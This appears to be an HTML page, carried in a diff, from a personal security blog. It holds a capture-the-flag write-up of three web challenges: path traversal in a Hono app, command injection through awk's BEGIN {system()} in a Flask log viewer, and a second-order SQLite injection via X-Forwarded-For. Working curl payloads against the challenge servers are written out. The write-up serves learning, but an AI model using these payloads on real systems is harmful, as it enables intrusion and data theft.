+    &lt;a href=&quot;/&quot;&gt;Back to Top&lt;/a&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+  `)
+  return c.json({
+    location: `/result/${filename}.html`
+  })
+})
+
+const port = 3000
+console.log(`Server is running on port ${port}`)
+
+serve({
+  fetch: app.fetch,
+  port
+})
+</code></pre>
+<ul>
+<li>Vulnerable function <code>getResultContent</code> allows us to read files with path traversal-:</li>
+</ul>
+<pre><code class="language-js">async function getResultContent(type) {
+  return await readFile(`${import.meta.dirname}/${type}`, 'utf-8')
+}
+</code></pre>
+<ul>
+<li>But how can we access <code>c.req.text</code> and pass the file-:</li>
+</ul>
+<pre><code class="language-js">app.post('/save', async c =&gt; {
+  const type = await c.req.text()
+  const content = await getResultContent(type)
+  const filename = randomString()
+</code></pre>
+<ul>
+<li>The comments of <a target="_blank" rel="noopener" href="https://github.com/honojs/hono/blob/main/src/request.ts">request</a> reveals that <code>.text()</code> returns the body's value of  Content-Type <code>text/plain</code> and return it as the value.</li>
+</ul>
+<pre><code class="language-typescript"> /**
+   * `.text()` can parse Request body of type `text/plain`
+   *
+   * @see {@link https://hono.dev/docs/api/request#text}
+   *
+   * @example
+   * ```ts
+   * app.post('/entry', async (c) =&gt; {
+   *   const body = await c.req.text()
+   * })
+   * ```
+</code></pre>
+<ul>
+<li>The body will be like <code>-d &quot;../../../../../../flag&quot;</code> to read the flag.</li>
+</ul>
+<pre><code class="language-bash"> curl http://34.170.146.252:40060/save -d &quot;../../../../../../flag&quot;
+</code></pre>
+<img width="983" height="435" alt="image" src="https://github.com/user-attachments/assets/487ce8c3-330f-487a-b42b-54595e4ab8eb" />
+<hr>
+<h3 id="log-viewer">Log Viewer</h3>
+<hr>
+<img width="815" height="460" alt="image" src="https://github.com/user-attachments/assets/481a3f3f-a28a-4ff9-aea8-3732e9a91cea" />
+<hr>
+<ul>
+<li>Source Code-:</li>
+</ul>
+<pre><code class="language-python3">import subprocess
+from flask import Flask, render_template, request
+
+
+app = Flask(__name__)
+
+
+@app.route(&quot;/&quot;, methods=[&quot;GET&quot;, &quot;POST&quot;])
+def index():
+    query = &quot;&quot;
+    log = &quot;&quot;
+    if request.method == &quot;POST&quot;:
+        query = request.form.get(&quot;query&quot;, &quot;&quot;)
+
+        command = [&quot;awk&quot;, f&quot;/{query}/&quot;, &quot;info.log&quot;]
+        result = subprocess.run(
+            command,
+            capture_output=True,
+            timeout=0.5,
+            text=True,
+        )
+        log = result.stderr or result.stdout
+    
+    return render_template(
+        &quot;index.html&quot;,
+        log=log,
+        query=query,
+    )
+</code></pre>
+<ul>
+<li>The vulnerable code is shown below.It receives body query <code>query</code> and pass it to subprocess <code>awk /{query}/ info.log</code>.Regex is expected but we can gain RCE.</li>
+</ul>
+<pre><code class="language-python3">command = [&quot;awk&quot;, f&quot;/{query}/&quot;, &quot;info.log&quot;]
+        result = subprocess.run(
+            command,
+            capture_output=True,
+            timeout=0.5,
+            text=True,
+        )
+</code></pre>
+<ul>
+<li>Awk normally allows perl language execution with the code below.</li>
+</ul>
+<blockquote>
+<p>BEGIN {system(&quot;/bin/sh&quot;)}</p>
+</blockquote>
+<ul>
+<li>Playing with the code in python interpreter, I tested with a new line and got an error <code>^ unexpected newline or end of string\n</code></li>
+</ul>
+<img width="1824" height="252" alt="image" src="https://github.com/user-attachments/assets/48990b7c-973c-48d6-a668-4eb0540e504c" />
+<ul>
+<li>Now, I matched the two slashes with <code>/</code> to fit the two slashes in it.I got no error.</li>
+</ul>
+<img width="1295" height="251" alt="image" src="https://github.com/user-attachments/assets/4972625e-bb04-48b0-a47b-df6d7e06dab1" />
+<ul>
+<li>Then, I tried to check if the regex parser also executes perl code.I placed the <code>BEGIN</code> code in the new lines middle and got a <code>/bin/sh</code> shell.</li>
+</ul>
+<pre><code class="language-python3">&gt;&gt;&gt; command = [&quot;awk&quot;, '//\nBEGIN {system(&quot;/bin/bash&quot;)}\n//', &quot;info.log&quot;]
+&gt;&gt;&gt; result = subprocess.run(
+...             command,
+...             text=True
+...         )
+
+</code></pre>
+<img width="857" height="146" alt="image" src="https://github.com/user-attachments/assets/39cd3c79-2f8b-44f1-bb35-6fb34b4ac084" />
+<ul>
+<li>Urlencoding the payload to read the flag-:</li>
+</ul>
+<pre><code>/%0ABEGIN%20{system(&quot;cat%20/*.txt&quot;)}%0a/
+</code></pre>
+<ul>
+<li>Curly curl-:</li>
+</ul>
+<pre><code class="language-bash">curl -s http://34.170.146.252:29894/ -d 'query=/%0ABEGIN%20{system(&quot;cat%20/*.txt;&quot;)}%0a/' -o result.txt;head -n 100 result.txt
+</code></pre>
+<ul>
+<li>Flag-: <code>Alpaca{th3_AWK_Pr0gr4mming_Lan9u4g3}</code></li>
+</ul>
+<img width="1459" height="419" alt="image" src="https://github.com/user-attachments/assets/eaf29950-703e-4f3e-bace-bf22a8ee4b8b" />
+<hr>
+<h3 id="ip-blocked-secret">Ip-blocked-secret</h3>
+<hr>
+<img width="606" height="246" alt="image" src="https://github.com/user-attachments/assets/1af6d1a0-5cd2-41b8-b5ae-418bdc606d72" />
+<hr>
+<ul>
+<li>Files-:</li>
+</ul>
+<img width="426" height="110" alt="image" src="https://github.com/user-attachments/assets/2da32d5b-7e05-4ded-b941-6b8251ee9525" />
+<ul>
+<li>The flag gets stored in table <code>flag</code> as shown in <code>init_db.py</code>-:</li>
+</ul>
+<pre><code class="language-python3">db.execute(&quot;&quot;&quot;
+    CREATE TABLE IF NOT EXISTS flag (
+        flag TEXT NOT NULL
+    )
+&quot;&quot;&quot;)
+db.execute(f&quot;&quot;&quot;
+    INSERT INTO flag (flag) VALUES ('{FLAG}')
+&quot;&quot;&quot;)
+</code></pre>
+<ul>
+<li>We have two sql injection  sinks in route <code>/</code> and <code>/set</code>-:</li>
+</ul>
+<pre><code class="language-python3">#Line 55
+# Second order sql injection
+@app.get(&quot;/&quot;)
+def index():
+    ip = request.headers.get(&quot;X-Forwarded-For&quot;, request.remote_addr)
+    sid = session.get(&quot;sid&quot;, None)
+    if not IPV4_RE.fullmatch(ip):
+        return &quot;Invalid IP&quot;, 400
+        
+    data = g.db.execute(f&quot;&quot;&quot;
+        SELECT secret, ip FROM secrets WHERE id='{sid}'
+    &quot;&quot;&quot;).fetchone()
+</code></pre>
+<ul>
+<li>The main sink we can control  in <code>/set</code>, you'll notice that after the <code>INSERT</code> gets executed, it returns the value of the id and save it in <code>sid</code> in the flask session.-:</li>
+</ul>
+<pre><code class="language-python3">@app.post(&quot;/set&quot;)
+def set():
+    ip = request.headers.get(&quot;X-Forwarded-For&quot;, request.remote_addr)
+    secret = request.form.get(&quot;secret&quot;, &quot;&quot;)
+    if not IPV4_RE.fullmatch(ip):
+        return &quot;Invalid IP&quot;, 400
+    
+    secret = secret.replace(&quot;'&quot;, &quot;''&quot;)
+    cur = g.db.execute(f&quot;&quot;&quot;
+        INSERT INTO secrets (ip, secret)
+        VALUES ('{ip}', '{secret}')
+        ON CONFLICT(ip) DO UPDATE SET
+            secret = excluded.secret
+        RETURNING id
+    &quot;&quot;&quot;)
+    session[&quot;sid&quot;] = cur.fetchone()[&quot;id&quot;]
+    g.db.commit()
+</code></pre>
+<ul>
+<li>Other tidbits to understand-:</li>
+<li>The regex is flawed because <code>.</code> is a special character in regex and should be escaped leaving us a sink that allows us to pass special characters instead of ipv4 addresses.-:</li>
+</ul>
+<blockquote>
+<p>\d{,3}: Matches between 0 and 3 consecutive digits
+.: Matches any single character (except a newline), not a literal
+dot.re.ASCII: Restricts the \d shorthand to match only standard ASCII digits [0-9] instead of all Unicode digits.
+So you can pass <code>...</code> or in our case <code>'/*</code> to exploit the sql injection</p>
+</blockquote>
+<pre><code class="language-regex">re.compile(r&quot;\d{,3}.\d{,3}.\d{,3}.\d{,3}&quot;, re.ASCII)
+</code></pre>
+<ul>
+<li>The body <code>secret</code> replaces any quote <code>'</code> with <code>''</code> making sql injection impossible with quotes for now (I think).</li>
+</ul>
+<pre><code class="language-python3">secret = secret.replace(&quot;'&quot;, &quot;''&quot;)
+</code></pre>
+<ul>
+<li>Exploiting it-:</li>
+<li>Firstly, we pass <code>'/*</code> to <code>X-Forwarded-For</code> to do multi line comments and also because we can close it unlike <code>--</code>.I'll pass the payload in it to show you the visual idea instead of just imagining it.</li>
+</ul>
+<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
+        VALUES (''/*---everything is on comment mode for now', '{secret}')
+        ON CONFLICT(ip) DO UPDATE SET
+            secret = excluded.secret
+        RETURNING id
+</code></pre>
+<ul>
+<li>Then, we start the payload secret with <code>*/</code> to close our long comment and normalize the insert statement because only two values are required which elimates the trailing quotes<code>'</code> and the comma leaving us like this-:</li>
+</ul>
+<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
+        VALUES (''/*', '*/')
+        ON CONFLICT(ip) DO UPDATE SET
+            secret = excluded.secret
+        RETURNING id
+</code></pre>
+<ul>
+<li>Perfecting the statement for two values and end the statement with a comma and a multiline  comment. I added double quotes because it allows us to call an sqlite column from a table-:</li>
+</ul>
+<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
+        VALUES (''/*', '*/,&quot;id&quot;)/*')
+        ON CONFLICT(ip) DO UPDATE SET
+            secret = excluded.secret
+        RETURNING id
+</code></pre>
+<ul>
+<li>The next step is to insert a subquery with the second insert value argument to read flag from flag.</li>
+</ul>
+<blockquote>
+<p>While inserting the flag value, it will get saved in column secret which can also return later and read in our cookie</p>
+</blockquote>
+<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
+        VALUES (''/*', '*/,(SELECT &quot;flag&quot; from flag))/*')
+        ON CONFLICT(ip) DO UPDATE SET
+            secret = excluded.secret
+        RETURNING id
+</code></pre>
+<ul>
+<li>Lastly, the keyword <code>RETURNING</code> allows us to return values in <code>sqlite3</code> which is  useful.We can also return another column as another e.g <code>secret</code> instead of id.</li>
+</ul>
+<pre><code class="language-sql">RETURNING secret as id
+</code></pre>
+<ul>
+<li>Final visual idea-:</li>
+</ul>
+<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
+        VALUES (''/*', '*/,(SELECT &quot;flag&quot; from flag)) RETURNING secret as id/*')
+        ON CONFLICT(ip) DO UPDATE SET
+            secret = excluded.secret
+        RETURNING id
+</code></pre>
+<ul>
+<li>Curling time-:</li>
+</ul>
+<pre><code class="language-bash">curl -v http://34.170.146.252:23733/set -H &quot;X-Forwarded-For: '/*&quot; -d 'secret=*/,(SELECT &quot;flag&quot; from flag)) RETURNING secret as id/*'
+</code></pre>
+<img width="910" height="267" alt="image" src="https://github.com/user-attachments/assets/1b9952b3-1eb2-40d6-a57e-dde7910233dd" />
+<ul>
+<li>Flag-:</li>
+</ul>
+<img width="768" height="55" alt="image" src="https://github.com/user-attachments/assets/32f4c664-6ac4-413c-80dd-1e0898d5acfd" />
+<hr>
+
+              
+              <section class="more-writeups" aria-labelledby="more-writeups-title">
+  <div class="mw-head">
+    <h2 id="more-writeups-title">More Writeups</h2>
+    <a class="mw-all" href="/#ctf-competitions">All CTF Competitions &rarr;</a>
+  </div>
+  <div class="mw-grid">
+<a class="mw-card" href="/posts/ctf/BICTF2024/writeup.html" title="BICTF2024">
+  <span class="mw-tag">BICTF2024</span>
+  <span class="mw-title">BICTF2024</span>
+  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
+</a>
+<a class="mw-card" href="/posts/ctf/BroncoCTF25/writeup.html" title="BroncoCTF25">
+  <span class="mw-tag">BroncoCTF25</span>
+  <span class="mw-title">BroncoCTF25</span>
+  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
+</a>
+<a class="mw-card" href="/posts/ctf/BsidesCTF/2025/writeup.html" title="2025">
+  <span class="mw-tag">BsidesCTF</span>
+  <span class="mw-title">2025</span>
+  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
+</a>
+<a class="mw-card" href="/posts/ctf/BsidesMumbai/writeup.html" title="BsidesMumbai">
+  <span class="mw-tag">BsidesMumbai</span>
+  <span class="mw-title">BsidesMumbai</span>
+  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
+</a>
+<a class="mw-card" href="/posts/ctf/Buckeye2024/writeup.html" title="Buckeye2024">
+  <span class="mw-tag">Buckeye2024</span>
+  <span class="mw-title">Buckeye2024</span>
+  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
+</a>
+<a class="mw-card" href="/posts/ctf/CTF-CREATION/HackconCTF25/writeup.html" title="HackconCTF25">
+  <span class="mw-tag">CTF-CREATION</span>
+  <span class="mw-title">HackconCTF25</span>
+  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
+</a>
+  </div>
+  
+</section>
+              
+              <footer class="site-foot">
+                <span>&copy; 2027 SENSEIXENUS</span>
+                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
+              </footer>
+            </section>
+          </div>
+
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
+
+  <nav class="taskbar" aria-label="Taskbar">
+    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
+      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+    </button>
+    <span class="tb-sep" aria-hidden="true"></span>
+    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
+      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
+      <span class="task-label">File Explorer</span>
+    </button>
+
+    <div class="tray">
+      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
+        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-moon"/></svg>
+        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-sun"/></svg>
+      </button>
+      <span class="tray-clock"><span id="clockTime">--:-- --</span><span id="clockDate">--/--/----</span></span>
+      <button class="show-desktop" type="button" id="showDesktop" aria-label="Show desktop" title="Show desktop"></button>
+    </div>
+  </nav>
+
+  <div class="start-menu" id="startMenu" aria-hidden="true">
+    <div class="sm-left">
+      <a class="sm-item" href="/"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg><span>Home</span></a>
+      <a class="sm-item" href="/#notes"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Notes</span></a>
+      <a class="sm-item" href="/#tryhackme"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>TryHackMe</span></a>
+      <a class="sm-item" href="/#hack-the-box"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-term"/></svg><span>Hack The Box</span></a>
+      <a class="sm-item" href="/#articles"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Articles</span></a>
+      <a class="sm-item" href="/#proving-grounds"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>Proving Grounds</span></a>
+      <a class="sm-item" href="/#vulnhub"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>VulnHub</span></a>
+    </div>
+    <div class="sm-right">
+      <div class="sm-user">
+        <span class="sm-avatar"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-cat"/></svg></span>
+        <span class="sm-usertext"><strong>SENSEIXENUS</strong><small>root&#128128;senseicat:~#</small></span>
+      </div>
+      <div class="sm-sep" aria-hidden="true"></div>
+      <a class="sm-rlink" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">Resume</a>
+      <a class="sm-rlink" href="https://github.com/SENSEiXENUS" target="_blank" rel="noopener">GitHub</a>
+      <a class="sm-rlink" href="https://twitter.com/sense1xenus" target="_blank" rel="noopener">Twitter / X</a>
+      <div class="sm-shutdown">
+        <button type="button" class="sm-off" id="shutdownBtn"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-power"/></svg><span>Shut down</span></button>
+      </div>
+    </div>
+  </div>
+
+  <div class="modal" id="closeModal" aria-hidden="true">
+    <div class="dialog" role="dialog" aria-modal="true" aria-labelledby="dlgTitle">
+      <div class="dialog-title"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg><span>File Explorer</span><button class="dialog-x" type="button" data-close-modal aria-label="Close dialog">&times;</button></div>
+      <div class="dialog-body">
+        <svg class="dialog-icon" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-info"/></svg>
+        <div>
+          <p id="dlgTitle" class="dialog-head">You can't close the internet.</p>
+          <p class="dialog-text">Minimize the window instead &mdash; the grind never stops.</p>
+        </div>
+      </div>
+      <div class="dialog-actions">
+        <button class="btn" type="button" data-close-modal>Cancel</button>
+        <button class="btn primary" type="button" id="confirmMin">Minimize</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="shutdown-screen" id="shutdownScreen" aria-hidden="true">
+    <div class="shutdown-inner">
+      <div class="spinner" aria-hidden="true"></div>
+      <p class="shutdown-text" id="shutdownText">Shutting down&hellip;</p>
+      <button class="btn primary restart" type="button" id="restartBtn" hidden>Restart</button>
+    </div>
+  </div>
+
+  <div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+  <script src="/assets/js/highlight.min.js?v=2026-12-21b" defer></script>
+  <script src="/assets/js/w7.js?v=2026-12-21b" defer></script>
+</body>
+</html>
